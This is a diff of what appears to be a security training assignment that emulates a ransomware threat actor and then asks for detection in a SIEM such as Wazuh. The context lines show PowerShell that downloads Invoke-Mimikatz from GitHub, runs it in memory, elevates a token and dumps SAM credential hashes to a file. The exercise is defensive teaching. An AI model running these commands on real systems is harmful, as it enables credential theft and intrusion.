@@ -27,7 +27,7 @@ Source: https://techcrunch.com/2019/04/02/arizona-beverages-ransomware/
 
 
 
-End Script:
+Final Script:
 
 ```
 
@@ -52,14 +52,6 @@ Stop-Process -Id $chromeProcess.Id
 iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/dievus/PowerShellForPentesters/main/Tools/Invoke-Mimikatz.ps1')
 Invoke-Mimikatz -Command token::elevate | out-null
 Invoke-Mimikatz -Command lsadump::sam | Out-File -FilePath C:\Users\Public\Documents\file.txt
-
-
-
-
-
-
-
-
 
 ```
 ## **Deliverable 3: Use your chosen detection tools to identify the host, process, file or activity that flags activity by your chosen threat actor.  Dashboards in wazuh or your selected SIEM are encouraged, alternatively, canned queries with your conditions are fine too.**
